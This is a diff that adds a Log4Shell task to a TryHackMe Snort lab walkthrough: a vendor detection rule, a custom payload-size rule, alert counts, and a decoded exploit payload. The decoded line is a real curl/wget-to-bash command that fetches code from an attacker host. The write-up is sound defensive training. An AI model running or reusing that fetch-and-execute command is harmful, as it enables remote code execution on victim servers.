@@ -2,10 +2,10 @@
 
 A walkthrough of [TryHackMe's "Snort Challenge - The Basics" room](https://tryhackme.com/room/snortchallenges1):
 writing IDS rules from scratch against real capture files to detect HTTP, FTP, PNG/GIF,
-and BitTorrent traffic, debugging a set of deliberately broken rules, and using an
-externally-sourced rule to investigate an MS17-010 (EternalBlue) exploitation attempt.
-This covers Tasks 1-7 of the room (in progress — Task 8, the Log4j external-rule task,
-isn't done yet).
+and BitTorrent traffic, debugging a set of deliberately broken rules, and using
+externally-sourced rules to investigate an MS17-010 (EternalBlue) exploitation attempt
+and a Log4Shell (Log4j) exploitation attempt. This covers the full room, Tasks 1-9
+(Tasks 1 and 9 are intro/conclusion with no exercise).
 
 Every rule below was written into `local.rules` and fired against the room's pcap files
 with `snort -c local.rules -r <file>.pcap -A console`, then the resulting `snort.log`
@@ -22,6 +22,7 @@ was pulled apart with `strings` and `grep` to answer the room's questions.
 | 5. Writing IDS Rules (Torrent Metafile) | Detect `.torrent` metafile downloads |
 | 6. Troubleshooting Rule Syntax Errors | Find and fix broken Snort rule syntax |
 | 7. Using External Rules (MS17-010) | Use a provided rule to investigate an EternalBlue exploitation attempt, then write a follow-up rule |
+| 8. Using External Rules (Log4j) | Use a provided rule to investigate a Log4Shell exploitation attempt, then write a payload-size rule and decode the delivered payload |
 
 ## Walkthrough
 
@@ -362,6 +363,66 @@ score:
 
 ![MS17-010 CVSS v2 base score of 9.3](screenshots/37-task7-cvss-v2-score.png)
 
+### 8. Using External Rules (Log4j)
+
+`TASK-8 (Log4j)` follows the same pattern as Task 7: a capture of a real Log4Shell
+(CVE-2021-44228) exploitation attempt, plus a provided rule to detect it. Running Snort
+with the supplied rule against the pcap logs **26** alerts (0.057% of the capture) —
+narrow enough that, unlike the MS17-010 rule in Task 7, it's already targeting the
+specific exploit request rather than a whole protocol exchange:
+
+![Provided rule detects 26 alerts](screenshots/38-task8-provided-rule-26-alerts.png)
+
+The run's Limits summary also reports `Log: 0` against `Event: 4`, distinguishing
+packets that triggered the detection *event* from packets actually written to the log:
+
+![Limits section: Log 0, Event 4](screenshots/39-task8-limits-log0-event4.png)
+
+Reading the alert log itself shows the provided rule by name — a FOX-SRT signature
+for "Possible Apache Log4J RCE Request Observed" — firing on a TCP packet from
+`46.166.139.111:54940` to `198.71.247.91:80`, with a reference straight to LunaSec's
+write-up on the Log4Shell zero-day:
+
+![Log4j alert log entry citing the FOX-SRT rule](screenshots/40-task8-log4j-alert-log-entry.png)
+
+The second half of the task asks for a custom rule in the empty `local-1.rules` file,
+this time built around payload *size* rather than a content match — detecting packets
+whose payload falls within a specific byte-length range (`770` to `855` bytes):
+
+```
+alert tcp any any <> any any (msg: "Detecting file with expected payload byte range"; dsize:770<>855; sid:1000001; rev:1;)
+```
+
+![Custom dsize-range rule in local-1.rules](screenshots/41-task8-custom-rule-local-1-rules.png)
+
+Running that rule against the same capture logs **41** alerts (0.089%) — a broader net
+than the vendor rule, since it catches any packet in that size range rather than only
+ones matching the specific exploit signature:
+
+![41 alerts for the dsize-range rule](screenshots/42-task8-custom-rule-41-alerts.png)
+
+One question asks for the CVSS v2 score of Log4Shell itself — **9.3 (High)**, the same
+published NVD base score as MS17-010 (CVE-2021-44228):
+
+![Log4j CVSS v2 base score of 9.3](screenshots/43-task8-cvss-v2-score.png)
+
+Last step: the room provides a Base64 string pulled from the malicious LDAP/JNDI
+payload and asks what it decodes to. Running it through a Base64 decoder reveals the
+second-stage command the exploit was trying to execute on the victim — a fetch-and-pipe
+one-liner that pulls a payload from an attacker-controlled host and runs it straight
+through `bash`:
+
+```
+(curl -s 45.155.205.233:5874/162.0.228.253:80||wget -q -O- 45.155.205.233:5874/162.0.228.253:80)|bash
+```
+
+![Base64 decode revealing the curl/wget/bash payload](screenshots/44-task8-base64-decode-payload.png)
+
+That one line is the actual point of Log4Shell as an RCE chain: the vulnerable
+application logs an attacker-controlled string, Log4j resolves the embedded JNDI
+lookup, and the string that comes back is code that executes on the server — in this
+case, a command that would pull down and run whatever the attacker hosts next.
+
 ## Key takeaways
 
 - **Bidirectional (`<>`) vs one-way (`->`) operators matter.** Traffic like HTTP or FTP
@@ -383,8 +444,17 @@ score:
   the 12 packets that actually mattered for identifying *what* was being accessed.
   Detection and triage are different jobs, and it often takes a broad rule followed by
   a narrow one to do both.
+- **Content matches and size matches catch different things.** The Task 8 vendor rule
+  matched on the exploit string itself; the follow-up `dsize` rule matched on payload
+  *length* alone, with no idea what the traffic actually contained. That's why it
+  logged more (41 vs. 26) — size ranges are a cruder signal than content, useful when a
+  size profile is distinctive but not a substitute for knowing what's actually inside
+  the packet.
+- **A detection rule tells you an exploit fired; decoding the payload tells you what it
+  did.** The Log4j alert confirms *that* a JNDI injection attempt happened, but the
+  Base64-encoded second stage is what shows the actual intent — in this case, a
+  curl/wget-to-bash one-liner meant to pull down and execute further code.
 
 ## Status
 
-Tasks 1-7 complete (80% room progress). Task 8 (Log4j external rules) is still in
-progress and will be added once done.
+Room complete: all 9 tasks finished (100% room progress).
